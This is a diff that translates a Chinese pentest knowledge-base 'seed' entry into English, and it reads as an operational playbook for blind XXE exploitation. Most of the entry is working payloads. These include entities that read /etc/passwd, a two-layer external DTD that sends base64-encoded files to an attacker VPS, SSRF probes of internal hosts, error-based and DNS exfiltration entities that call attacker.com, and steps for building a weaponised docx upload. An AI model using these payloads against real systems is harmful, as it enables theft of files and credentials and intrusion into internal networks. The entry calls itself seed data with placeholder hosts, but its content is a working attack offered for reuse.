@@ -1,55 +1,55 @@
-# [种子] XXE 盲注 OOB → 外带 /etc/passwd 与内网探测
+# [seed] Blind XXE OOB → exfiltrate /etc/passwd and probe the internal network
 
-## 场景分类
-渗透测试 / Web 漏洞利用
+## Scenario category
+Pentest / web exploitation
 
-## 目标概述
-某 Web 接口接受 XML 请求体（SOAP / 上传 docx 解析 / 自定义 API），不回显内容（即"盲 XXE"）。利用外部 DTD + 参数实体技巧把目标文件外带回攻击者服务器。
+## Target overview
+A web endpoint accepts an XML body (SOAP / docx parsing on upload / custom API) and does not echo content (i.e. "blind XXE"). Use external DTDs + parameter-entity tricks to exfiltrate target files to the attacker's server.
 
-## 完整执行链路
+## Full execution chain
 
-1. 探测点
-   - 任何 Content-Type 含 `xml` / `soap` / 文件上传 docx/xlsx/pptx（含 XML）/ SVG
-   - 注入测试 payload 后看响应：报错 / 时延 / OOB 回连
-2. 首先试有回显的简单 XXE
+1. Injection points
+   - Anything with `xml` / `soap` in Content-Type / file uploads of docx/xlsx/pptx (contain XML) / SVG
+   - After injecting a test payload, watch the response: error / delay / OOB callback
+2. First try the simple XXE with echo
    ```xml
    <?xml version="1.0"?>
    <!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]>
    <r>&x;</r>
    ```
-3. 无回显但 OOB 通 → 用外部 DTD
-   - 在自己 VPS 上放 evil.dtd
-   - 触发服务器加载并外带
-4. OOB 也不通 → 看是否能用 error-based / blind boolean
-5. 拿到 /etc/passwd 后扩展面：
-   - 内网端口扫描（XXE → SSRF）
-   - 读应用配置文件（数据库密码 / 私钥）
-   - 触发 SSRF 打云元数据 → 见 seed-006
+3. No echo but OOB works → use an external DTD
+   - Host evil.dtd on your own VPS
+   - Trigger the server to load it and exfiltrate
+4. OOB does not work either → try error-based / blind boolean
+5. Once /etc/passwd is obtained, expand the surface:
+   - Internal port scanning (XXE → SSRF)
+   - Read application config files (database passwords / private keys)
+   - Trigger SSRF against cloud metadata → see seed-006
 
-## 踩坑记录
+## Pitfall log
 
-| 问题 | 原因 | 解决方案 | 耗时 |
+| Problem | Cause | Fix | Time spent |
 |------|------|---------|------|
-| 直接 SYSTEM "file://" 报错 | 解析器禁用了 ENTITY 引用 | 改用参数实体 (%) 嵌套 | 30min |
-| 文件含 `<` `>` `&` 导致 DTD 解析爆炸 | XML 规范禁止参数实体里有特殊字符 | 用 `php://filter` 包一层 base64 | 40min |
-| OOB 服务器 80 端口收到回连但 payload 没拼接好 | DTD 嵌套层数搞错 | 严格对照 OOB 模板（外层 + 内层） | 1h |
-| 文件读取了但只读到一半 | XML 限制实体长度（XML_MAX_TOKEN_BYTES） | 分段读取 + 偏移 | 1h |
-| 内网 SSRF 全是 connection refused | 应用所在网段没开内部服务 | 改 localhost / 127.0.0.1 / 内部 service 名（K8s） | 30min |
-| Java 应用打不通 | Java 默认 XML 解析器禁了 SYSTEM | 试 `jar:` 协议 / 或换 SOAP 接口可能用的是 Apache Xerces 老版本 | 数小时 |
+| Direct SYSTEM "file://" errors out | Parser disabled ENTITY references | Switch to nested parameter entities (%) | 30min |
+| File containing `<` `>` `&` breaks DTD parsing | The XML spec forbids special characters in parameter entities | Wrap in `php://filter` base64 | 40min |
+| OOB server gets a callback on port 80 but the payload is not assembled right | Wrong DTD nesting depth | Compare strictly against the OOB template (outer + inner) | 1h |
+| File read but only halfway | XML limits entity length (XML_MAX_TOKEN_BYTES) | Read in chunks + offsets | 1h |
+| Internal SSRF all connection refused | The app's subnet has no internal services open | Try localhost / 127.0.0.1 / internal service names (K8s) | 30min |
+| Java app not exploitable | Java's default XML parser disables SYSTEM | Try the `jar:` protocol / or switch to a SOAP endpoint possibly using an old Apache Xerces | hours |
 
-## 工具链发现
+## Toolchain findings
 
-- **XXEinjector** 自动化 XXE 利用（Ruby）
-- **Burp Collaborator** / **interactsh** 是 OOB 必备
-- **dnslog.cn / oast.online** 国内/国外 DNS-only OOB
-- 上传文件场景：**docx 是 zip + xml**，把 word/document.xml 改了再压缩回去就能注入
-- **payloads-all-the-things** XXE 章节是最全 cheatsheet
+- **XXEinjector** automates XXE exploitation (Ruby)
+- **Burp Collaborator** / **interactsh** are essential for OOB
+- **dnslog.cn / oast.online** domestic/international DNS-only OOB
+- Upload scenarios: **docx is zip + xml**; modify word/document.xml and recompress to inject
+- **payloads-all-the-things** has the most complete XXE chapter
 
-## 关键代码/命令
+## Key code/commands
 
-OOB 标准两层 DTD（内带 base64 文件外带）：
+Standard OOB two-layer DTD (with base64 file exfiltration):
 
-**evil.dtd（放在攻击者 VPS）**：
+**evil.dtd (hosted on the attacker's VPS)**:
 
 ```xml
 <!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
@@ -57,7 +57,7 @@ OOB 标准两层 DTD（内带 base64 文件外带）：
 %all;
 ```
 
-**目标请求体**：
+**Target request body**:
 
 ```xml
 <?xml version="1.0"?>
@@ -69,23 +69,23 @@ OOB 标准两层 DTD（内带 base64 文件外带）：
 <r>any</r>
 ```
 
-**攻击者起 HTTP 服务收数据**：
+**Attacker starts an HTTP server to collect data**:
 
 ```bash
 python3 -m http.server 8000
-# 收到 GET /exfil?d=cm9vdDp4OjA6MDpyb290Oi9yb290Oi9iaW4vYmFzaAo...
+# receives GET /exfil?d=cm9vdDp4OjA6MDpyb290Oi9yb290Oi9iaW4vYmFzaAo...
 echo 'cm9vdDp4OjA6MDpyb290Oi9yb290Oi9iaW4vYmFzaAo=' | base64 -d
 # → root:x:0:0:root:/root:/bin/bash
 ```
 
-XXE → SSRF 内网扫描：
+XXE → SSRF internal network scanning:
 
 ```xml
 <!DOCTYPE r [<!ENTITY x SYSTEM "http://172.16.0.10:8080/admin">]>
 <r>&x;</r>
 ```
 
-错误回显（error-based）—— 让 XML 解析器在错误信息里返回内容：
+Error-based echo — make the XML parser return content in the error message:
 
 ```xml
 <!DOCTYPE r [
@@ -97,65 +97,65 @@ XXE → SSRF 内网扫描：
 <r>x</r>
 ```
 
-**docx 上传 XXE**（很多文档处理类应用受影响）：
+**docx upload XXE** (many document-processing apps are affected):
 
 ```bash
 unzip target.docx -d unpacked/
-# 编辑 unpacked/word/document.xml，把开头改成：
+# Edit unpacked/word/document.xml and change the beginning to:
 # <?xml version="1.0"?>
 # <!DOCTYPE w:document [...XXE payload...]>
 zip -r evil.docx unpacked/*
-# 上传 evil.docx
+# Upload evil.docx
 ```
 
-## 对本包的改进建议
+## Improvement suggestions for this package
 
-- `pentest-tools/references/web-attack-cheatsheet.md` 应该有 XXE 完整章节（OOB / error / blind / docx upload / svg）
-- bootstrap manifest 增加 interactsh-client（如果还没）
-- routing 已含 XXE，但建议显式加"XXE OOB 外带"路由
+- `pentest-tools/references/web-attack-cheatsheet.md` should have a complete XXE chapter (OOB / error / blind / docx upload / svg)
+- Add interactsh-client to bootstrap manifest (if not already)
+- routing already includes XXE, but suggest explicitly adding a "XXE OOB exfiltration" route
 
-## 可复用的模式/脚本片段
+## Reusable patterns/script snippets
 
-**XXE 类型决策树**：
+**XXE type decision tree**:
 
 ```text
-有回显     → 直接 SYSTEM "file://" 出
-报错有回显 → error-based payload（嵌套两层 + 故意触发解析失败）
-全无回显   → OOB 标准两层 DTD（DNS / HTTP）
-DNS 通 HTTP 不通 → 用 DNS exfil（base32 编码后做子域）
+Echo present        → direct SYSTEM "file://" output
+Error echo present  → error-based payload (two-level nesting + deliberately break parsing)
+No echo at all      → OOB standard two-layer DTD (DNS / HTTP)
+DNS works, HTTP not → use DNS exfil (base32-encode and use as subdomain)
 ```
 
-**XXE 协议清单（按解析器测试）**：
+**XXE protocol list (test per parser)**:
 
 ```text
-file://          → 读本地文件（最常见）
+file://          → read local files (most common)
 http://, https:// → SSRF
-ftp://           → 老版本 Java 也支持
-gopher://        → 极少数 PHP 解析器
-expect://        → PHP 安装 expect 扩展时可命令执行
-jar://           → Java 解压远程 jar 中文件
-netdoc://        → 老版本 Java 替代 file://
+ftp://           → old Java versions also support
+gopher://        → very few PHP parsers
+expect://        → command execution when PHP has the expect extension
+jar://           → Java extract files from a remote jar
+netdoc://        → old Java replacement for file://
 ```
 
-**DNS exfil（最弱通道）**：
+**DNS exfil (weakest channel)**:
 
 ```xml
 <!ENTITY % file SYSTEM "file:///etc/hostname">
 <!ENTITY % eval "<!ENTITY &#x25; ext SYSTEM 'http://%file;.attacker.com/x'>">
 %eval;
 %ext;
-<!-- DNS log 收到 hostname.attacker.com -->
+<!-- DNS log receives hostname.attacker.com -->
 ```
 
-## 进化动作
-- [ ] web-attack-cheatsheet.md 增加 XXE 完整章节
-- [ ] bootstrap-manifest 检查 interactsh-client
-- [x] routing 已含 XXE 入口
+## Evolution actions
+- [ ] Add a complete XXE chapter to web-attack-cheatsheet.md
+- [ ] Check interactsh-client in bootstrap-manifest
+- [x] routing already includes the XXE entry
 
-## 环境信息
-- 攻击者 VPS（公网 IP，开放 80/8000/53）
-- 目标: 任何接受 XML 输入的 Web（PHP/Java/Python lxml/.NET 都受影响）
-- OOB: interactsh / dnslog.cn / 自建 DNS
+## Environment info
+- Attacker VPS (public IP, 80/8000/53 open)
+- Target: any web app accepting XML input (PHP/Java/Python lxml/.NET all affected)
+- OOB: interactsh / dnslog.cn / self-hosted DNS
 
-## 脱敏要求
-本条目为种子数据，基于公开 Web 漏洞利用模式编写，不涉及真实生产目标。所有域名/IP 为占位符。
+## Sanitization requirements
+This entry is seed data written from public web exploitation patterns and involves no real production target. All domains/IPs are placeholders.
